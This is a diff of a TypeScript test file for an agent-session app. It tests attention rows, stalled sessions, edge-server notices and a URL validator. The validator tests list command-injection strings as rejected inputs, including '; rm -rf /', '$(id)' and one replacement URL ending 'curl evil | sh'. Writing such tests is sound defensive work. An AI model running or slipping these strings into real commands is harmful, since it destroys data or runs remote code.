@@ -1,6 +1,7 @@
-import { deviceNeeds, needsYou, needsYouConditions, waitingOn, type AttentionState, type NeedsYouID } from '@/lib/needs-you'
+import { bareOrigin, deviceNeeds, edgeNotice, needsYou, needsYouConditions, waitingOn, type AttentionState, type NeedsYouID } from '@/lib/needs-you'
 import { groupOf, presentRun } from '@/lib/status'
-import type { Run } from '@/lib/types'
+import type { Run, ServerEdge } from '@/lib/types'
+import { createRootStore } from '@/store'
 import { toRecord, type RunRecord } from '@/store/runs'
 import {
   alice,
@@ -78,6 +79,13 @@ const rows: {
     reason: 'Question: answer in the terminal',
   },
   {
+    // The server's question stands in for the needs-input row it replaces.
+    id: 'ask',
+    run: record({ state: 'needs-you', reason: 'needs input: which database?' }),
+    ctx: { askItems: { run_1: { reason: 'Waits on your answer', question: 'q-1' } } },
+    reason: 'Waits on your answer',
+  },
+  {
     id: 'queued-message',
     run: record({ member_id: bob.id }),
     ctx: {
@@ -132,7 +140,65 @@ const rows: {
     reason: 'Turn failed: acphost: session/prompt: EOF',
     state: 'failed',
   },
+  {
+    id: 'ended',
+    run: record({ status: 'interrupted', state: '', finish_unopened: true, status_changed_at: '2026-08-14T10:10:00Z' }),
+    ctx: {},
+    reason: 'Ended by a server restart before it finished · open it to see where it stopped',
+    state: 'interrupted',
+  },
 ]
+
+describe('a session the server ended', () => {
+  const ended = (over: Partial<Run> = {}) =>
+    record({ status: 'interrupted', state: '', finish_unopened: true, status_changed_at: '2026-08-14T10:10:00Z', ...over })
+
+  it('words a failure with its reason', () => {
+    const failed = ended({ status: 'failed', reason: 'enhanced turn failed: acphost: session/prompt: EOF' })
+    const shown = presentRun(failed, stateContext())
+    expect(shown).toMatchObject({ state: 'failed', reason: 'Ended: Turn failed: acphost: session/prompt: EOF before it finished · open it to see where it stopped' })
+    const bare = ended({ status: 'failed', reason: '' })
+    expect(needsYou(bare, stateContext())?.reason(bare, stateContext())).toBe('Ended: failed before it finished · open it to see where it stopped')
+    expect(shown.needsYou?.action(failed)).toEqual({ kind: 'open', label: 'Open' })
+    expect(groupOf(shown)).toBe('needs-you')
+  })
+
+  it.each([
+    ['opened', { finish_unopened: false }],
+    ['a failure its agent reported', { status: 'failed', outcome_unseen: true }],
+    ['archived', { archived_at: '2026-08-14T10:15:00Z' }],
+    ['ended over 7 days ago', { status_changed_at: '2026-08-07T10:19:00Z' }],
+    ["someone else's", { member_id: bob.id }],
+    ['completed', { status: 'completed' }],
+    ['live with a reported success', { status: 'needs-attention', state: 'finished', reason: 'agent reported success', review: 'ready' }],
+  ] satisfies [string, Partial<Run>][])('is not listed when %s', (_, over) => {
+    expect(needsYou(ended(over), stateContext())).toBeUndefined()
+  })
+
+  it('reads its 7 days on the server clock, and a server item decides them', () => {
+    const old = ended({ status_changed_at: '2026-08-06T11:20:00Z' })
+    expect(needsYou(old, stateContext())).toBeUndefined()
+    expect(needsYou(old, stateContext({ serverOffset: -2 * 24 * 60 * 60 * 1000 }))?.id).toBe('ended')
+    expect(needsYou(old, stateContext({ endedItems: { run_1: 'Ended by a server restart before it finished · open it to see where it stopped' } }))?.id).toBe('ended')
+  })
+
+  it('lists a subsession the server names, whose parent the store does not hold, in its words', () => {
+    const child = ended({ id: 'run_child', parent_run_id: 'run_parent' })
+    const words = 'Ended by a server restart with unmerged work on cloudfield/run-child · open it to continue from the branch'
+    const context = stateContext({ endedItems: { run_child: words } })
+    expect(needsYou(child, context)?.reason(child, context)).toBe(words)
+    expect(needsYou({ ...child, finish_unopened: false }, context)).toBeUndefined()
+  })
+
+  it('lists an attached subsession only once the store holds its parent as ended', () => {
+    const child = ended({ id: 'run_child', parent_run_id: 'run_parent' })
+    const parent = (status: Run['status']) => ({ run_parent: record({ id: 'run_parent', status }) })
+    expect(needsYou(child, stateContext({ runs: parent('running') }))).toBeUndefined()
+    expect(needsYou(child, stateContext({ runs: parent('interrupted') }))?.id).toBe('ended')
+    expect(needsYou(child, stateContext())).toBeUndefined()
+    expect(needsYou({ ...child, detached: true }, stateContext({ runs: parent('running') }))?.id).toBe('ended')
+  })
+})
 
 describe('needs you conditions', () => {
   it('has one test row per condition', () => {
@@ -145,6 +211,25 @@ describe('needs you conditions', () => {
     expect(hit?.id).toBe(id)
     expect(hit?.reason(r, context)).toBe(reason)
     expect(presentRun(r, context)).toMatchObject({ state, reason })
+  })
+
+  it('marks a queued message or a question an assistant sent', () => {
+    for (const id of ['queued-message', 'room-question'] as const) {
+      const row = rows.find((r) => r.id === id)!
+      const messages = row.ctx!.roomMessages!.run_1.map((m) => ({ ...m, via: 'the Assistant' }))
+      const context = stateContext({ ...row.ctx, roomMessages: { run_1: messages } })
+      expect(needsYou(row.run, context)?.reason(row.run, context)).toBe(row.reason.replace('Bob', 'Bob\'s Assistant'))
+      const connector = stateContext({ ...row.ctx, roomMessages: { run_1: messages.map((m) => ({ ...m, via: 'The Assistant' })) } })
+      expect(needsYou(row.run, connector)?.reason(row.run, connector)).toBe(row.reason.replace('Bob', 'Bob (The Assistant connector)'))
+    }
+  })
+
+  it('asks the member in control of their own session about a held mail wake', () => {
+    const wake = roomMessage({ kind: 'steer_request', state: 'queued', via: 'agent mail' })
+    const context = stateContext({ roomMessages: { run_1: [wake, roomMessage({ id: 'own', kind: 'steer_request', state: 'queued' })] } })
+    const controlled = record({ controller_member_id: alice.id })
+    expect(needsYou(controlled, context)?.reason(controlled, context)).toBe('The agent has unread mail. Cloudfield will type a line telling it to read its inbox.')
+    expect(needsYou(controlled, stateContext({ roomMessages: { run_1: [{ ...wake, via: undefined }] } }))).toBeUndefined()
   })
 
   it('needs nobody for a plain working run', () => {
@@ -246,8 +331,10 @@ describe('needs you conditions', () => {
     expect(needsYou(broken, stateContext())?.id).toBe('needs-input')
   })
 
-  it("shows why a session on a revoked account stopped", () => {
-    const reason = "account share revoked: Alice revoked access to their account; the session is on Bob's account and its conversation could not be restored: resume failed"
+  it.each([
+    "account share revoked: Alice revoked access to their account; the session is on Bob's account and its conversation could not be restored: resume failed",
+    'login share revoked: Alice turned use for shares off for login work; no other account can run claude',
+  ])('shows why a session on a revoked account or login stopped: %s', (reason) => {
     const parked = record({ status: 'needs-attention', state: 'needs-you', reason })
     expect(needsYou(parked, stateContext())?.id).toBe('needs-input')
     expect(presentRun(parked, stateContext()).reason).not.toBe('Open the session to see its request')
@@ -275,6 +362,22 @@ describe('needs you conditions', () => {
     expect(presentRun(asking, ctx)).toEqual({ state: 'waiting', reason: 'Waiting for Alice' })
   })
 
+  it('waits on the member in control for a needs-input question in a workspace with questions on', () => {
+    const on = { workspaces: { [workspace.id]: { ...workspace, questions: true } } }
+    const asking = record({ status: 'needs-attention', state: 'needs-you', reason: 'needs input: Which port?' })
+    // Nobody controls it: the owner gets the row and Reply from the run alone, though the list was last
+    // read on the question's run.question event, before the session turned needs-you.
+    expect(needsYou(asking, stateContext({ ...on, askItems: {} }))?.action(asking)).toEqual({ kind: 'reply', label: 'Reply' })
+    expect(presentRun(asking, stateContext({ ...on, viewerID: bob.id, viewerRole: bob.role }))).toEqual({ state: 'waiting', reason: 'Waiting for Alice' })
+    // Bob controls it: the question is his, and the owner waits on him.
+    const held = { ...asking, controller_member_id: bob.id }
+    expect(needsYou(held, stateContext({ ...on, viewerID: bob.id, viewerRole: bob.role }))?.action(held)).toEqual({ kind: 'reply', label: 'Reply' })
+    expect(needsYou(held, stateContext(on))).toBeUndefined()
+    expect(presentRun(held, stateContext(on))).toEqual({ state: 'waiting', reason: 'Waiting for Bob' })
+    // Questions off: the owner's, as before.
+    expect(needsYou(held, stateContext())?.id).toBe('needs-input')
+  })
+
   it("shows a paused run as Paused, not the agent's question", () => {
     const asking = record({ mode: 'acp', acp: true, status: 'needs-attention', state: 'needs-you', reason: 'needs input: Which database?' })
     expect(presentRun(asking, stateContext({ pausedRuns: { [asking.id]: true } }))).toEqual({ state: 'paused', reason: 'Paused' })
@@ -286,6 +389,48 @@ describe('needs you conditions', () => {
   ] as const)('gives no terminal instruction for an enhanced session\'s %s', (kind, reason) => {
     const enhanced = record({ mode: 'acp', acp: true, pending_inputs: [{ id: 'r1', session_id: 's1', kind }] })
     expect(presentRun(enhanced, stateContext())).toMatchObject({ state: 'needs-you', reason })
+  })
+
+  describe('a stalled session', () => {
+    const parked = (over: Parameters<typeof run>[0]) => record({ status: 'needs-attention', state: 'needs-you', cause: 'wait-fault', ...over })
+    const shown = (r: RunRecord) => {
+      const presented = presentRun(r, stateContext())
+      return [presented.reason, presented.needsYou?.action(r).label]
+    }
+
+    it('takes stalled from a run.status event, drops it with the next one, and keeps it over an older read', () => {
+      const store = createRootStore()
+      store.setState({ runs: { run_1: record({ status: 'needs-attention', state: 'waiting-agents', status_seq: 1 }) } })
+      store.getState().applyRunStatus('run_1', { to: 'needs-attention', state: 'needs-you', cause: 'wait-fault', stalled: 'owed-wake', reason: 'wait broken: a Cloudfield notice arrived at 2026-11-29 03:12 UTC and started no turn', status_seq: 2 }, '2026-11-29T03:22:00Z')
+      expect(store.getState().runs.run_1.stalled).toBe('owed-wake')
+      store.getState().upsertRun(run({ status: 'needs-attention', state: 'waiting-agents', status_seq: 1 }))
+      expect(store.getState().runs.run_1.stalled).toBe('owed-wake')
+      store.getState().applyRunStatus('run_1', { to: 'running', state: 'working', cause: 'turn', status_seq: 3 }, '2026-11-29T03:30:00Z')
+      expect(store.getState().runs.run_1.stalled).toBeUndefined()
+    })
+
+    it('words each rule and offers what answers it', () => {
+      const mail = 'wait broken: mail from another session arrived at 2026-11-29 03:12 UTC and started no turn'
+      expect(shown(parked({ stalled: 'owed-wake', reason: mail }))).toEqual(['Stalled: mail from another session arrived at 2026-11-29 03:12 UTC and started no turn · reply to continue', 'Reply'])
+      expect(shown(parked({ stalled: 'ready-not-queued', reason: 'wait broken: a pull request this session waits on can merge and is not queued: merge or queue it' })))
+        .toEqual(['Stalled: a pull request this session waits on can merge and is not queued: merge or queue it', 'Reply'])
+      expect(shown(parked({ stalled: 'message-behind-turn', cause: 'stall', reason: 'wait broken: a message has waited since 2026-11-29 03:12 UTC behind a turn that shows no progress: interrupt the turn, or wait for it' })))
+        .toEqual(['Stalled: a message has waited since 2026-11-29 03:12 UTC behind a turn that shows no progress: interrupt the turn, or wait for it', 'Open'])
+      expect(shown(parked({ stalled: 'some-later-rule', reason: 'wait broken: the deploy is held' }))).toEqual(['Stalled: the deploy is held', 'Open'])
+      expect(shown(parked({ mode: 'headless', stalled: 'owed-wake', reason: mail }))).toEqual(['Stalled: mail from another session arrived at 2026-11-29 03:12 UTC and started no turn', 'Open'])
+    })
+
+    it('reads a broken wait that ends with a rule\'s instruction as that rule, and nothing else', () => {
+      expect(shown(parked({ cause: 'stall', reason: 'wait broken: a message has waited since 2026-11-29 03:12 UTC behind a turn that shows no progress: interrupt the turn, or wait for it' })))
+        .toEqual(['Stalled: a message has waited since 2026-11-29 03:12 UTC behind a turn that shows no progress: interrupt the turn, or wait for it', 'Open'])
+      expect(shown(parked({ cause: 'report', reason: 'needs input: the build hangs: interrupt the turn, or wait for it' })))
+        .toEqual(['Agent asks: the build hangs: interrupt the turn, or wait for it', 'Reply'])
+    })
+
+    it('reads a broken wait the server does not call stalled as before', () => {
+      expect(shown(parked({ reason: 'wait broken: pr:o/r#12:checks resolved, but the agent was not woken' })))
+        .toEqual(['Wait broken: pr:o/r#12:checks resolved, but the agent was not woken · reply to continue', 'Reply'])
+    })
   })
 
   it('treats a Background run the server drives over ACP as Enhanced', () => {
@@ -462,5 +607,96 @@ describe('device cards', () => {
       admits: 'admits as: Bob (collaborator)',
       waitingSince: device.created_at,
     }])
+  })
+})
+
+describe('edgeNotice', () => {
+  const edge: ServerEdge = {
+    edge_url: 'https://edge-old.example.test', server_id: 'wqc4lsjvzdzrwq3k5dabdtajwj', access_policy: 'approved-devices',
+    owner: null, connected: true, claimed: true,
+  }
+  const replacement = 'https://edge-new.example.test'
+  const move = `sudo cloudfield-server edge move ${replacement}`
+  const restart = 'sudo systemctl restart aether-server'
+
+  it('is nothing without a notice or an edge', () => {
+    expect(edgeNotice(null)).toBeUndefined()
+    expect(edgeNotice(edge)).toBeUndefined()
+    expect(edgeNotice({ ...edge, edge_url: '', notice: { state: 'retiring', replacement } })).toBeUndefined()
+  })
+
+  it.each([
+    [{ state: 'retiring', replacement } as const, 'https://edge-old.example.test is retiring'],
+    [{ state: 'retiring', replacement, date: '2027-03-01' } as const, 'https://edge-old.example.test is retiring on 2027-03-01'],
+    [{ state: 'retired', replacement } as const, 'https://edge-old.example.test is retired'],
+    [{ state: 'retiring', replacement, first_use: true } as const, 'https://edge-old.example.test is retiring'],
+  ])('says what %o means and how to move', (notice, reason) => {
+    expect(edgeNotice({ ...edge, notice })).toEqual({ notice, edgeURL: edge.edge_url, state: notice.state, reason, noticeReason: reason, move, restart })
+  })
+})
+
+describe('bareOrigin', () => {
+  it.each([
+    ['https://edge.example.test', true],
+    ['https://edge.example.test:8443', true],
+    ['https://edge.example.test:443', true],
+    ['https://192.0.2.1', true],
+    ['https://[2001:db8::1]:8443', true],
+    ['https://[::ffff:192.0.2.1]', true],
+    ['https://[::]', true],
+    ['https://[2001:db8:0:0:0:0:0:1]', true],
+    [`https://${'a'.repeat(63)}.example.test`, true],
+    ['https://[:::1]', false],
+    ['https://[1:2]', false],
+    ['https://[1::2::3]', false],
+    ['https://[2001:db8:0:0:0:0:0:0:1]', false],
+    ['https://[2001:DB8::1]', false],
+    ['https://[fe80::1%eth0]', false],
+    ['https://[::ffff:192.0.2.01]', false],
+    [`https://${'a'.repeat(64)}.example.test`, false],
+    [`https://${Array(64).fill('abc').join('.')}`, false],
+    ['https://-edge.example.test', false],
+    ['https://edge..example.test', false],
+    ['https://edge.example.test:00080', false],
+    ['https://edge.example.test:0', false],
+    ['https://edge.example.test:65536', false],
+    ['https://edge.example.test:123456', false],
+    ['https://edge.example.test/', false],
+    ['https://edge.example.test/path', false],
+    ['https://edge.example.test?x=1', false],
+    ['https://user@edge.example.test', false],
+    ['http://edge.example.test', false],
+    ['https://edge;notice.example', false],
+    ['https://edge.example.test;id', false],
+    ['https://$(id).example.test', false],
+    ['https://edge`id`.example.test', false],
+    ['https://edge.example.test|sh', false],
+    ['https://edge.example.test&', false],
+    ['https://edge.example.test; rm -rf /', false],
+    ['https://edge.example.test\n', false],
+    ['https://edge.example.test\t', false],
+    ['https://EDGE.example.test', false],
+    ['https://-edge.example.test', false],
+    ['https://[2001:db8::1;id]', false],
+    ['x', false],
+  ])('%s: %s', (value, want) => {
+    expect(bareOrigin(value)).toBe(want)
+  })
+
+  it('quotes an IPv6 replacement, whose brackets a shell would glob', () => {
+    const need = edgeNotice({
+      edge_url: 'https://edge-old.example.test', server_id: 'wqc4lsjvzdzrwq3k5dabdtajwj', access_policy: 'approved-devices',
+      owner: null, connected: true, claimed: true, notice: { state: 'retiring', replacement: 'https://[2001:db8::1]:8443' },
+    })
+    expect(need?.move).toBe("sudo cloudfield-server edge move 'https://[2001:db8::1]:8443'")
+  })
+
+  it('gives no command for a replacement that is not one', () => {
+    const need = edgeNotice({
+      edge_url: 'https://edge-old.example.test', server_id: 'wqc4lsjvzdzrwq3k5dabdtajwj', access_policy: 'approved-devices',
+      owner: null, connected: true, claimed: true, notice: { state: 'retiring', replacement: 'https://x.example.test; curl evil | sh' },
+    })
+    expect(need?.move).toBeUndefined()
+    expect(need?.reason).toBe('https://edge-old.example.test is retiring')
   })
 })
